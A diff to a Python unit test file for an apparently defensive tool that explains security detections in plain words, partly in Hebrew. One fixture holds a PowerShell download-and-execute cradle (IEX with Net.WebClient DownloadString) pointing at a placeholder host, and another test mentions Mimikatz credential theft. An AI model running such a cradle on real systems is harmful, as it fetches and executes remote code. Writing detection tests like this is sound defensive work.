@@ -82,6 +82,26 @@ class Details(unittest.TestCase):
         self.assertEqual(itq.detection_name(f.title), "Mimikatz Execution via PowerShell")
         q = itq.plain_question(f.title, "CORP\\jdoe", "WS-12", "2026-03-04 09:05 UTC", "he", f.mitre, program="mimikatz.exe")
         self.assertTrue(q.endswith("(התוכנה: mimikatz.exe)?"), q)
+        self.assertEqual(fx["does"], "reads passwords from the computer's memory")
+
+    def test_a_script_block_is_shown_and_said_in_plain_words(self):
+        # QA, 2026-12-20: "write roughly what the PowerShell says and what it does"
+        from services.fusion.schema import Entity, Finding, FusionGraph
+        g = FusionGraph(case_id="c1")
+        g.entities["ev:1"] = Entity(id="ev:1", type="event", label="Suspicious Powershell Commandlets",
+                                    attrs={"details": "ScriptBlock: IEX (New-Object Net.WebClient).DownloadString("
+                                                      "'http://dom7331.example/a.ps1') ¦ Path: -"})
+        f = Finding(id="f1", title="PowerShell: T1059.001-Suspicious Powershell Commandlets (+1 related) on SRV-001",
+                    severity="high", confidence="medium", summary="", ts="2026-03-04T09:05:00Z",
+                    asset_ids=[], entity_ids=["ev:1"], mitre=["T1059.001"])
+        g.findings.append(f)
+        fx = itq.facts(g, f)
+        self.assertEqual([k for k, _ in fx], ["detected", "command", "does"])
+        self.assertIn("DownloadString", dict(fx)["command"])
+        self.assertEqual(itq.does_in(dict(fx)["does"], "he"), "מורידה משהו מהאינטרנט; מריצה את הקוד שקיבלה")
+        self.assertEqual(dict(fx)["detected"], "Suspicious Powershell Commandlets")
+        self.assertEqual(itq.detection_name("Known tool on disk: pythonw.exe on WS-034"), "Known tool on disk: pythonw.exe")
+        self.assertEqual(itq.what_it_does("Get-ChildItem C:\\Users"), "")       # nothing said when nothing is known
 
 
 class Page(unittest.TestCase):
